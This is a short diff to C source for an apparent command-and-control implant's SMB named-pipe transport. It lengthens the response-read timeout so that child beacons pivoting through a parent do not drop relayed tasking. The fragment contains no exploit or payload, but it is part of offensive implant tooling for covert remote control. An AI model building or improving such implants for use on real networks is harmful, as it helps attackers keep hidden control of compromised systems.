@@ -11,6 +11,14 @@
 
 #include <string.h>
 
+/* The parent only carries a child's response back when ITS beacon wakes and
+ * relays the queued frame. A 30s read timeout raced ordinary parent sleep
+ * intervals: the server had already marked the task dispatched, but the child
+ * closed the pipe before the relayed response arrived and the task stayed
+ * stuck in 'dispatched'. Wait as long as the parent-side pivot reader does;
+ * connect/write keep the shorter network timeout. */
+#define SMB_RESPONSE_TIMEOUT_MS 120000
+
 static int smb_post(const implant_config *cfg, const void *body,
                     size_t body_len, const char *agent_key,
                     transport_response *resp)
@@ -42,8 +50,8 @@ static int smb_post(const implant_config *cfg, const void *body,
     }
 
     unsigned char header[WIRE_HEADER_LEN];
-    if (smb_read_exact(pipe, header, sizeof(header), IMPLANT_NET_TIMEOUT,
-                       NULL) != 0) {
+    if (smb_read_exact(pipe, header, sizeof(header),
+                       SMB_RESPONSE_TIMEOUT_MS, NULL) != 0) {
         debug_log("smb: response header read failed (error %lu)",
                   (unsigned long)api.GetLastError());
     } else if (header[0] != WIRE_MAGIC_0 || header[1] != WIRE_MAGIC_1 ||
@@ -65,7 +73,7 @@ static int smb_post(const implant_config *cfg, const void *body,
                 memcpy(frame, header, WIRE_HEADER_LEN);
                 if (response_len &&
                     smb_read_exact(pipe, frame + WIRE_HEADER_LEN, response_len,
-                                   IMPLANT_NET_TIMEOUT, NULL) != 0) {
+                                   SMB_RESPONSE_TIMEOUT_MS, NULL) != 0) {
                     debug_log("smb: response body read failed (error %lu)",
                               (unsigned long)api.GetLastError());
                     xfree(frame);
